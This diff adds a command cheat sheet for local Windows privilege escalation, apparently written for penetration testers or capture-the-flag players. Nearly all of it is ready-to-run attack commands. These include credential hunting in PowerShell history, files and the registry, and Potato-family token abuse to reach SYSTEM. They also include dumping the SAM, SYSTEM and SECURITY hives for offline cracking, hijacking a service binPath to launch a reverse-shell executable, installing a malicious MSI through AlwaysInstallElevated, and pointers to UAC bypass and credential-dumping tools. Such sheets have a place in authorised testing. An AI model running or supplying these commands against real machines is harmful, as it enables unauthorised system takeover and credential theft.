@@ -1,0 +1,129 @@
+% privesc, windows, lolbas
+@ vars-common
+
+; Local Windows privilege escalation. Commands run ON the target (cmd/PowerShell).
+; Check binaries against LOLBAS (https://lolbas-project.github.io) and GTFOBins
+; for *nix-like ones. winPEAS/PowerUp/SharpUp are not shipped here — transfer them
+; (see network/file-transfer.cheat). PrintSpoofer/GodPotato for SeImpersonate.
+
+; ---- Enumeration ----
+
+# current privileges (look for SeImpersonate/SeBackup/SeRestore/SeDebug)
+whoami /priv
+
+# groups and SID
+whoami /groups
+
+# system info (hotfixes for kernel exploit matching)
+systeminfo
+
+# installed patches
+wmic qfe get HotFixID,InstalledOn
+
+# running services + their binary paths
+wmic service get Name,PathName,StartMode,StartName
+
+# stored credentials
+cmdkey /list
+
+# PowerShell history (often has passwords)
+type %APPDATA%\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
+
+# search files for passwords
+findstr /si password *.txt *.ini *.config *.xml 2>nul
+
+; ---- Token privileges -> SYSTEM ----
+
+# SeImpersonatePrivilege: PrintSpoofer (transfer the exe first)
+PrintSpoofer.exe -i -c cmd
+
+# SeImpersonatePrivilege: GodPotato (pick the .NET version)
+GodPotato.exe -cmd "cmd /c whoami"
+
+# SeBackupPrivilege: read SAM/SYSTEM by backing up the hives
+reg save HKLM\SAM C:\Temp\SAM & reg save HKLM\SYSTEM C:\Temp\SYSTEM
+
+; ---- Services ----
+
+# unquoted service path (space + writable parent dir = plant exe)
+wmic service get Name,PathName | findstr /i /v """" | findstr /i "Program Files"
+
+# weak service permissions -> change binPath to your payload, then restart
+sc config "<service>" binPath= "C:\Temp\rev.exe" & sc stop "<service>" & sc start "<service>"
+
+; ---- Registry / install misconfigs ----
+
+# AlwaysInstallElevated (both keys =1 -> run a malicious MSI as SYSTEM)
+reg query HKCU\Software\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated & reg query HKLM\Software\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+
+# install the MSI (build it with msfvenom -f msi, see payloads/msfvenom.cheat)
+msiexec /quiet /qn /i C:\Temp\eleven.msi
+
+# autorun programs (writable target = SYSTEM/admin on logon)
+reg query HKLM\Software\Microsoft\Windows\CurrentVersion\Run
+
+; ---- Scheduled tasks ----
+
+# list non-Microsoft tasks and their actions
+schtasks /query /fo LIST /v | findstr /i "TaskName Task To Run"
+
+; ---- Run as another user ----
+
+# run a command with captured creds
+runas /user:<domain>\<user> "cmd /c whoami"
+
+# PowerShell: run as another user via a credential object
+powershell -c "$p=ConvertTo-SecureString '<password>' -AsPlainText -Force;$c=New-Object System.Management.Automation.PSCredential('<domain>\<user>',$p);Start-Process cmd -Credential $c"
+
+; ---- Enumeration script (transfer, then run) ----
+
+# winPEAS
+.\winPEASx64.exe
+
+# PowerUp (PowerShell)
+powershell -ep bypass -c "Import-Module .\PowerUp.ps1; Invoke-AllChecks"
+
+; Windows privesc toolkit to transfer (none on the box; see file-transfer sheet):
+;   winPEASx64.exe / winPEAS.bat : github.com/peass-ng/PEASS-ng
+;   PowerUp.ps1                  : github.com/PowerShellMafia/PowerSploit (Privesc)
+;   SharpUp.exe / Seatbelt.exe   : github.com/GhostPack  (compile or use releases)
+;   LaZagne.exe                  : github.com/AlessandroZ/LaZagne  (dump stored creds)
+;   accesschk.exe (Sysinternals) : check service/file ACLs
+
+; ---- Token privileges -> SYSTEM (Potato family, pick by OS/build) ----
+; SeImpersonate/SeAssignPrimaryToken on a service account:
+;   PrintSpoofer  : github.com/itm4n/PrintSpoofer         (2016/2019)
+;   GodPotato     : github.com/BeichenDream/GodPotato     (2012-2022, .NET)
+;   JuicyPotatoNG : github.com/antonioCoco/JuicyPotatoNG
+;   RoguePotato   : github.com/antonioCoco/RoguePotato    (needs a redirector)
+; SeBackup/SeRestore -> read SAM+SYSTEM (below) or ntds.dit on a DC
+; SeTakeOwnership   -> takeown /f <file> then icacls to grant yourself
+; SeLoadDriver      -> load a vulnerable driver (EoPLoadDriver + Capcom)
+
+; ---- Dump SAM/SYSTEM, then crack/PtH offline ----
+
+# with SeBackupPrivilege: save hives, exfil, run secretsdump locally
+reg save HKLM\SAM C:\Temp\SAM & reg save HKLM\SYSTEM C:\Temp\SYSTEM & reg save HKLM\SECURITY C:\Temp\SECURITY
+
+; then on attacker: secretsdump.py -sam SAM -system SYSTEM -security SECURITY LOCAL
+
+; ---- DLL hijacking / unquoted path ----
+
+# find missing DLLs a privileged process loads (Procmon) or writable service dir;
+# drop a payload DLL named as the expected import. Build with msfvenom -f dll.
+
+; ---- Autologon / stored credentials ----
+
+# registry autologon creds
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" | findstr /i "DefaultUserName DefaultPassword"
+
+# saved RDP / credential manager entries
+cmdkey /list & dir /a %APPDATA%\Microsoft\Credentials
+
+; ---- Kernel exploit matching (offline, from systeminfo) ----
+; wesng: pip install wesng   -> wes.py systeminfo.txt    (Windows Exploit Suggester NG)
+; Watson.exe (GhostPack) runs on-host for .NET-based detection
+
+; ---- UAC bypass (medium -> high integrity, local admin) ----
+; fodhelper / computerdefaults registry hijack, or use a known bypass module;
+; reference: github.com/hfiref0x/UACME  (akagi). Check integrity: whoami /groups | findstr Label
